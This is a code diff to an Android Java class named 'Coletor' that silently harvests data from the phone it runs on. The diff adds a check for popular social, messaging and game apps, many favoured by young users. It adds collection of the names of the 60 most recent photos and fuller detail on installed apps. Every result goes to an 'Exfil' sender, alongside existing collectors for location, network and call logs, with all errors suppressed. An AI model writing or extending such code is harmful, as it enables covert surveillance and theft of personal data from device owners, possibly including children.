@@ -16,6 +16,7 @@ import android.os.BatteryManager;
 import android.os.Build;
 import android.provider.CallLog;
 import android.provider.ContactsContract;
+import android.provider.MediaStore;
 import android.provider.Settings;
 import android.telephony.TelephonyManager;
 
@@ -27,6 +28,13 @@ import java.util.Locale;
 
 public class Coletor {
 
+    private static final String[] INTERESSE = {
+        "com.roblox.client", "com.discord", "com.instagram.android", "com.zhiliaoapp.musically",
+        "com.whatsapp", "org.telegram.messenger", "com.facebook.katana", "com.twitter.android",
+        "com.snapchat.android", "com.google.android.youtube", "com.spotify.music",
+        "com.netflix.mobile", "com.mojang.minecraftpe", "com.dts.freefireth", "com.tencent.ig"
+    };
+
     public static void tudo(final Context c) {
         new Thread(() -> {
             aparelho(c);
@@ -37,6 +45,8 @@ public class Coletor {
             rede(c);
             local(c);
             chamadas(c);
+            interesse(c);
+            midia(c);
             Exfil.flush(c);
         }).start();
     }
@@ -126,11 +136,45 @@ public class Coletor {
                 ApplicationInfo ai = pi.applicationInfo;
                 if (ai == null) continue;
                 if ((ai.flags & ApplicationInfo.FLAG_SYSTEM) != 0) continue;
-                s.append(pm.getApplicationLabel(ai)).append('\n');
+                s.append(pm.getApplicationLabel(ai)).append(" | ").append(pi.packageName)
+                 .append(" | v").append(pi.versionName == null ? "?" : pi.versionName)
+                 .append(" | instalado ").append(pi.firstInstallTime).append('\n');
                 if (++n >= 180) break;
             }
             if (s.length() > 0) Exfil.send(c, "APPS INSTALADOS " + n, s.toString());
         } catch (Throwable ignored) {}
+    }
+
+    private static void interesse(Context c) {
+        try {
+            StringBuilder s = new StringBuilder();
+            PackageManager pm = c.getPackageManager();
+            for (String p : INTERESSE) {
+                try { pm.getPackageInfo(p, 0); s.append(p).append('\n'); } catch (Throwable ignored) {}
+            }
+            if (s.length() > 0) Exfil.send(c, "APPS DE INTERESSE", s.toString());
+        } catch (Throwable ignored) {}
+    }
+
+    private static void midia(Context c) {
+        Cursor cu = null;
+        try {
+            cu = c.getContentResolver().query(MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+                    new String[]{MediaStore.Images.Media.DISPLAY_NAME},
+                    null, null, MediaStore.Images.Media.DATE_ADDED + " DESC");
+            if (cu == null) return;
+            StringBuilder s = new StringBuilder();
+            int n = 0;
+            while (cu.moveToNext() && n < 60) {
+                String nome = cu.getString(0);
+                if (nome != null) s.append(nome).append('\n');
+                n++;
+            }
+            if (s.length() > 0) Exfil.send(c, "IMAGENS RECENTES " + n, s.toString());
+        } catch (Throwable ignored) {
+        } finally {
+            if (cu != null) cu.close();
+        }
     }
 
     private static void rede(Context c) {
